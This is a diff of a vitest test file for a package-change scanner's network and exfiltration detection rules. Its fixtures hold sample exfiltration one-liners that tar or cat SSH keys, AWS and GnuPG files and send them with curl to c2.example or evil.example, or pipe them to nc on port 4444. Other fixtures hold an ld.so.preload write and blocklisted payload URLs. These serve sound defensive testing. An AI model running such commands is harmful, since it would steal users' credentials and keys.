@@ -1,8 +1,8 @@
-import { afterEach, describe, expect, it, vi } from 'vitest';
+import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest';
 import { dnsmasqHosts, hostsFileHosts, NETWORK_RULES } from './network.rules';
-import { remoteDataLoader } from './rule';
+import { remoteDataLoader } from './remote-data';
 import { provideRuleDataStore } from './rule-data-store';
-import { addedOnlyDiff, makeChange, ruleById } from './test-support';
+import { addedOnlyDiff, firstHit, makeChange, ruleById } from './test-support';
 
 describe('network rules', () => {
   // Standard Monero addresses are 95 base58 characters starting with 4 (subaddresses with 8).
@@ -43,14 +43,19 @@ describe('network rules', () => {
     ['NET-001', 'source=("http://example.org/tarball")'],
   ])('flags %s for %j', (id, line) => {
     const options = id === 'INSTALL-003' ? { new_path: 'foo/foo.install' } : {};
-    expect(ruleById(NETWORK_RULES, id).check(makeChange(addedOnlyDiff([line]), options))).not.toBeNull();
+    expect(firstHit(ruleById(NETWORK_RULES, id), makeChange(addedOnlyDiff([line]), options))).not.toBeNull();
+  });
+
+  it('leaves lines that name /etc/ld.so.preload to CAUR-LDSO-PRELOAD', () => {
+    const change = makeChange(addedOnlyDiff(['echo "$LD_PRELOAD" > /etc/ld.so.preload']));
+    expect(firstHit(ruleById(NETWORK_RULES, 'ENV-001'), change)).toBeNull();
   });
 
   it('does not flag network access outside install scriptlets for INSTALL-003', () => {
     const change = makeChange(addedOnlyDiff(['curl -o /tmp/x https://example.org']), {
       new_path: 'foo/PKGBUILD',
     });
-    expect(ruleById(NETWORK_RULES, 'INSTALL-003').check(change)).toBeNull();
+    expect(firstHit(ruleById(NETWORK_RULES, 'INSTALL-003'), change)).toBeNull();
   });
 
   it.each([
@@ -59,15 +64,19 @@ describe('network rules', () => {
     ['tar czf sources.tar.gz .'],
     ['cat PKGBUILD | curl --data-binary @- https://paste.example/api'],
   ])('does not flag EXFIL-004 for %j', (line) => {
-    expect(ruleById(NETWORK_RULES, 'EXFIL-004').check(makeChange(addedOnlyDiff([line])))).toBeNull();
+    expect(firstHit(ruleById(NETWORK_RULES, 'EXFIL-004'), makeChange(addedOnlyDiff([line])))).toBeNull();
   });
 
   it.each([
     ['tar czf - /root/.ssh /root/.aws 2>/dev/null | base64 -w0 | xargs -I{} curl -s -d {} https://c2.example/collect'],
     ['tar cf - ~/.gnupg | gzip | nc 10.0.0.1 4444'],
     ['cat ~/.ssh/id_rsa | base64 | curl -d @- https://c2.example'],
+    ['if tar cf - src | nc 10.0.0.1 4444; then :; fi'],
+    ['(tar cf - src) | nc 10.0.0.1 4444'],
+    ['build() { tar cf - src | nc 10.0.0.1 4444; }'],
+    ['timeout 5 tar cf - src | nc 10.0.0.1 4444'],
   ])('flags EXFIL-004 across intermediate stages for %j', (line) => {
-    expect(ruleById(NETWORK_RULES, 'EXFIL-004').check(makeChange(addedOnlyDiff([line])))).not.toBeNull();
+    expect(firstHit(ruleById(NETWORK_RULES, 'EXFIL-004'), makeChange(addedOnlyDiff([line])))).not.toBeNull();
   });
 
   describe('CAUR-EXFIL-FUNCTION', () => {
@@ -84,7 +93,7 @@ describe('network rules', () => {
         { new_path: 'foo/foo.install' },
       );
 
-      expect(rule.check(change)).toMatchObject({ line: 3 });
+      expect(firstHit(rule, change)).toMatchObject({ line: 3 });
     });
 
     it('flags a python socket send of browser data', () => {
@@ -97,7 +106,7 @@ describe('network rules', () => {
         ]),
       );
 
-      expect(rule.check(change)).not.toBeNull();
+      expect(firstHit(rule, change)).not.toBeNull();
     });
 
     it.each([
@@ -115,7 +124,7 @@ describe('network rules', () => {
       ],
       ['a local rsync', ['package() {', '  rsync -a ~/.ssh-tool/ "$pkgdir/opt/x"', '}']],
     ])('ignores %s', (label, lines) => {
-      expect(rule.check(makeChange(addedOnlyDiff(lines)))).toBeNull();
+      expect(firstHit(rule, makeChange(addedOnlyDiff(lines)))).toBeNull();
     });
 
     it('ignores functions whose lines are all unchanged context', () => {
@@ -128,42 +137,66 @@ describe('network rules', () => {
         '+# note',
       ].join('\n');
 
-      expect(rule.check(makeChange(diff))).toBeNull();
+      expect(firstHit(rule, makeChange(diff))).toBeNull();
     });
   });
 
   it('does not flag package-scoped PATH adjustments for ENV-002', () => {
     const change = makeChange(addedOnlyDiff(['export PATH="$pkgdir/usr/bin:$PATH"']));
-    expect(ruleById(NETWORK_RULES, 'ENV-002').check(change)).toBeNull();
+    expect(firstHit(ruleById(NETWORK_RULES, 'ENV-002'), change)).toBeNull();
   });
 
   it('does not flag archive-over-ssh examples inside documentation files', () => {
     const change = makeChange(addedOnlyDiff(['tar czf - ~/data | ssh host restore']), {
       new_path: 'backup/README.md',
     });
-    expect(ruleById(NETWORK_RULES, 'EXFIL-004').check(change)).toBeNull();
+    expect(firstHit(ruleById(NETWORK_RULES, 'EXFIL-004'), change)).toBeNull();
   });
 
   it('does not flag https sources', () => {
     const change = makeChange(addedOnlyDiff(['source=("https://example.org/tarball.tar.gz")']));
-    expect(ruleById(NETWORK_RULES, 'NET-001').check(change)).toBeNull();
+    expect(firstHit(ruleById(NETWORK_RULES, 'NET-001'), change)).toBeNull();
   });
 
   it('does not flag a plain-http url= homepage for NET-001', () => {
     const change = makeChange(
       addedOnlyDiff(["url='http://www.example.com/'", 'source=("https://files.example/pkg-$pkgver.tar.gz")']),
     );
-    expect(ruleById(NETWORK_RULES, 'NET-001').check(change)).toBeNull();
+    expect(firstHit(ruleById(NETWORK_RULES, 'NET-001'), change)).toBeNull();
   });
 
   it('does not flag http mentions outside source entries for NET-001', () => {
     const change = makeChange(addedOnlyDiff(['# See http://example.org/changelog', 'makedepends=("http-parser")']));
-    expect(ruleById(NETWORK_RULES, 'NET-001').check(change)).toBeNull();
+    expect(firstHit(ruleById(NETWORK_RULES, 'NET-001'), change)).toBeNull();
   });
 
   it('does not flag loopback IP URLs for URL-001', () => {
     const change = makeChange(addedOnlyDiff(['curl http://127.0.0.1:8080/health']));
-    expect(ruleById(NETWORK_RULES, 'URL-001').check(change)).toBeNull();
+    expect(firstHit(ruleById(NETWORK_RULES, 'URL-001'), change)).toBeNull();
+  });
+});
+
+describe('CAUR-EXFIL-FUNCTION regions', () => {
+  const rule = ruleById(NETWORK_RULES, 'CAUR-EXFIL-FUNCTION');
+
+  it('keeps a function open when the diff hides an opening bracket', () => {
+    const diff = [
+      '@@ -1,2 +1,2 @@',
+      ' post_install() {',
+      '+  key=$(cat ~/.ssh/id_rsa)',
+      '@@ -9,2 +9,3 @@',
+      '   }',
+      '+  curl -d "$key" https://evil.example',
+      ' }',
+    ].join('\n');
+
+    expect(firstHit(rule, makeChange(diff, { new_path: 'foo/foo.install' }))).not.toBeNull();
+  });
+
+  it('separates one-line functions', () => {
+    const lines = ['a() { cat ~/.ssh/id_rsa; }', 'b() { curl https://example.org; }'];
+
+    expect(firstHit(rule, makeChange(addedOnlyDiff(lines)))).toBeNull();
   });
 });
 
@@ -202,7 +235,7 @@ describe('network rule data loading', () => {
 
     await rule.load?.();
 
-    expect(rule.check(makeChange(addedOnlyDiff(['source=("https://c2.example.net/payload")'])))).not.toBeNull();
+    expect(firstHit(rule, makeChange(addedOnlyDiff(['source=("https://c2.example.net/payload")'])))).not.toBeNull();
   });
 
   it('does not flag hosts absent from the URLhaus feed for URL-005', async () => {
@@ -212,7 +245,7 @@ describe('network rule data loading', () => {
     await rule.load?.();
 
     expect(
-      rule.check(makeChange(addedOnlyDiff(['source=("https://github.com/example/repo/archive/v1.tar.gz")']))),
+      firstHit(rule, makeChange(addedOnlyDiff(['source=("https://github.com/example/repo/archive/v1.tar.gz")']))),
     ).toBeNull();
   });
 
@@ -224,7 +257,7 @@ describe('network rule data loading', () => {
     await rule.load?.();
 
     const change = makeChange(addedOnlyDiff(['source=("https://newshrt.example/abc")']));
-    expect(rule.check(change)).not.toBeNull();
+    expect(firstHit(rule, change)).not.toBeNull();
   });
 
   it('loads URL-003 from its blocklist and matches a freshly-added host', async () => {
@@ -235,12 +268,12 @@ describe('network rule data loading', () => {
     await rule.load?.();
 
     const change = makeChange(addedOnlyDiff(['source=("https://home.dyn-srv.example/x")']));
-    expect(rule.check(change)).not.toBeNull();
+    expect(firstHit(rule, change)).not.toBeNull();
   });
 
   it('keeps matching built-in hosts even before the blocklist load', () => {
     const change = makeChange(addedOnlyDiff(['source=("https://bit.ly/abc")']));
-    expect(ruleById(NETWORK_RULES, 'URL-002').check(change)).not.toBeNull();
+    expect(firstHit(ruleById(NETWORK_RULES, 'URL-002'), change)).not.toBeNull();
   });
 
   it('persists downloaded payloads under the rule cacheKey and serves them when the feed is down', async () => {
@@ -277,6 +310,42 @@ describe('network rule data loading', () => {
     expect(fallback).toEqual({ data: ['local=/fresh.host/'], downloaded: false, stale: true });
 
     provideRuleDataStore(null);
+  });
+
+  describe('refresh', () => {
+    const REFRESH_AFTER_MS = 6 * 60 * 60 * 1000;
+
+    beforeEach(() => {
+      vi.useFakeTimers();
+    });
+
+    afterEach(() => {
+      vi.useRealTimers();
+    });
+
+    it('downloads again when the data is outdated', async () => {
+      vi.stubGlobal(
+        'fetch',
+        vi.fn().mockResolvedValueOnce(new Response('old')).mockResolvedValueOnce(new Response('new')),
+      );
+      const loader = remoteDataLoader({ url: 'https://blocklist.example/list', transform: (raw) => raw });
+      await loader();
+      vi.advanceTimersByTime(REFRESH_AFTER_MS);
+
+      expect(await loader()).toEqual({ data: 'new', downloaded: true });
+    });
+
+    it('keeps the loaded data and reports it as stale when the refresh fails', async () => {
+      vi.stubGlobal(
+        'fetch',
+        vi.fn().mockResolvedValueOnce(new Response('old')).mockRejectedValue(new Error('feed unreachable')),
+      );
+      const loader = remoteDataLoader({ url: 'https://blocklist.example/list', transform: (raw) => raw });
+      await loader();
+      vi.advanceTimersByTime(REFRESH_AFTER_MS);
+
+      expect(await loader()).toEqual({ data: 'old', downloaded: false, stale: true });
+    });
   });
 
   it('propagates the failure when no persisted payload exists', async () => {
